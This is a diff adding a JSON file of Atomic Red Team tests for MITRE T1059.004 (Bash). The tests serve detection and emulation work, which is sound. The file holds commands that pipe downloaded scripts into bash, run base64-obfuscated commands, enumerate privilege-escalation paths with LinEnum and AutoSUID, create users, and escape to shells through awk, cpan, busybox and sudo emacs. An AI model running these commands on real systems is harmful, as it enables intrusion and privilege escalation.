@@ -1,0 +1,109 @@
+{
+  "ID": "T1059.004",
+  "Title": "Command and Scripting Interpreter: Bash",
+  "Description": "Adversaries abuse Bash/sh to execute arbitrary commands and scripts, run downloaded or in-memory payloads, escalate privileges, enumerate system and shell configuration, and obfuscate or break out into interactive shells via legitimate utilities.",
+  "atomic_tests": [
+    {
+      "title": "Create and Execute Bash Shell Script",
+      "auto_generated_guid": "7e7ac3ed-f795-4fa5-b711-09d6fbe9b873",
+      "description": "Creates and executes a simple sh script.",
+      "command": "sh -c \"echo 'echo Hello from the Atomic Red Team' > #{script_path}\"\nsh -c \"echo 'ping -c 4 #{host}' >> #{script_path}\"\nchmod +x #{script_path}\nsh #{script_path}\n"
+    },
+    {
+      "title": "Command-Line Interface",
+      "auto_generated_guid": "d0c88567-803d-4dca-99b4-7ce65e7b257c",
+      "description": "Uses curl and wget to download a remote payload and pipe it directly into bash for execution.",
+      "command": "curl -sS https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.004/src/echo-art-fish.sh | bash\nwget --quiet -O - https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1059.004/src/echo-art-fish.sh | bash\n"
+    },
+    {
+      "title": "Harvest SUID executable files",
+      "auto_generated_guid": "46274fc6-08a7-4956-861b-24cbbaa0503c",
+      "description": "Executes the AutoSUID script via bash to harvest SUID executable files for privilege escalation.",
+      "command": "chmod +x #{autosuid}\nbash #{autosuid}\n"
+    },
+    {
+      "title": "LinEnum tool execution",
+      "auto_generated_guid": "a2b35a63-9df1-4806-9a4d-5fe0500845f2",
+      "description": "Executes the LinEnum bash script to perform local privilege escalation discovery and enumeration.",
+      "command": "chmod +x #{linenum}\nbash #{linenum}\n"
+    },
+    {
+      "title": "New script file in the tmp directory",
+      "auto_generated_guid": "8cd1947b-4a54-41fb-b5ea-07d0ace04f81",
+      "description": "Creates a temporary script file via mktemp containing the id command and executes it with bash.",
+      "command": "TMPFILE=$(mktemp)\necho \"id\" > $TMPFILE\nbash $TMPFILE\n"
+    },
+    {
+      "title": "What shell is running",
+      "auto_generated_guid": "7b38e5cc-47be-44f0-a425-390305c76c17",
+      "description": "Discovers the currently running shell by inspecting $0 and the SHELL environment variable.",
+      "command": "echo $0\nif $(env |grep \"SHELL\" >/dev/null); then env |grep \"SHELL\"; fi\nif $(printenv SHELL >/dev/null); then printenv SHELL; fi\n"
+    },
+    {
+      "title": "What shells are available",
+      "auto_generated_guid": "bf23c7dc-1004-4949-8262-4c1d1ef87702",
+      "description": "Enumerates the shells available on the host by reading /etc/shells.",
+      "command": "cat /etc/shells \n"
+    },
+    {
+      "title": "Command line scripts",
+      "auto_generated_guid": "b04ed73c-7d43-4dc8-b563-a2fc595cba1a",
+      "description": "Runs a multi-line shell loop directly in a terminal session to echo a marker string repeatedly.",
+      "command": "for i in $(seq 1 5); do echo \"$i, Atomic Red Team was here!\"; sleep 1; done\n"
+    },
+    {
+      "title": "Obfuscated command line scripts",
+      "auto_generated_guid": "5bec4cc8-f41e-437b-b417-33ff60acf9af",
+      "description": "Base64-encodes and decodes the id command and pipes the decoded output into bash for execution.",
+      "command": "[ \"$(uname)\" = 'FreeBSD' ] && encodecmd=\"b64encode -r -\" && decodecmd=\"b64decode -r\" || encodecmd=\"base64 -w 0\" && decodecmd=\"base64 -d\"\nART=$(echo -n \"id\" | $encodecmd)\necho \"\\$ART=$ART\"\necho -n \"$ART\" | $decodecmd |/bin/bash\nunset ART\n"
+    },
+    {
+      "title": "Change login shell",
+      "auto_generated_guid": "c7ac59cb-13cc-4622-81dc-6d2fee9bfac7",
+      "description": "Creates a user, changes that user's login shell using chsh, and verifies the change in /etc/passwd.",
+      "command": "[ \"$(uname)\" = 'FreeBSD' ] && pw useradd art -g wheel -s /bin/csh || useradd -s /bin/bash art\ncat /etc/passwd |grep ^art\nchsh -s /bin/sh art\ncat /etc/passwd |grep ^art\n"
+    },
+    {
+      "title": "Environment variable scripts",
+      "auto_generated_guid": "bdaebd56-368b-4970-a523-f905ff4a8a51",
+      "description": "Stores a command inside an environment variable and pipes that variable's contents into /bin/sh for execution.",
+      "command": "export ART='echo \"Atomic Red Team was here... T1059.004\"'\necho $ART |/bin/sh\n"
+    },
+    {
+      "title": "Detecting pipe-to-shell",
+      "auto_generated_guid": "fca246a8-a585-4f28-a2df-6495973976a1",
+      "description": "Downloads a remote script with curl once without execution and once piped directly into bash to demonstrate pipe-to-shell behavior.",
+      "command": "cd /tmp\ncurl -s #{remote_url} |bash\nls -la /tmp/art.txt      \n"
+    },
+    {
+      "title": "Current kernel information enumeration",
+      "auto_generated_guid": "3a53734a-9e26-4f4b-ad15-059e767f5f14",
+      "description": "Enumerates the running kernel's name, release, and machine hardware information.",
+      "command": "uname -srm\n"
+    },
+    {
+      "title": "Shell Creation using awk command",
+      "auto_generated_guid": "ee72b37d-b8f5-46a5-a9e7-0ff50035ffd5",
+      "description": "Uses awk's BEGIN block to spawn an interactive system shell and break out of restricted environments.",
+      "command": "awk 'BEGIN {system(\"/bin/sh &\")}'"
+    },
+    {
+      "title": "Creating shell using cpan command",
+      "auto_generated_guid": "bcd4c2bc-490b-4f91-bd31-3709fe75bbdf",
+      "description": "Abuses cpan's shell-escape command to spawn an interactive system shell and break out of restricted environments.",
+      "command": "echo '! exec \"/bin/sh &\"' | PERL_MM_USE_DEFAULT=1  cpan"
+    },
+    {
+      "title": "Shell Creation using busybox command",
+      "auto_generated_guid": "ab4d04af-68dc-4fee-9c16-6545265b3276",
+      "description": "Uses busybox's built-in sh applet to spawn an interactive system shell and break out of restricted environments.",
+      "command": "busybox sh &"
+    },
+    {
+      "title": "emacs spawning an interactive system shell",
+      "auto_generated_guid": "e0742e38-6efe-4dd4-ba5c-2078095b6156",
+      "description": "Uses emacs's term function to spawn an interactive system shell and break out of restricted environments.",
+      "command": "sudo emacs -Q -nw --eval '(term \"/bin/sh &\")'"
+    }
+  ]
+}
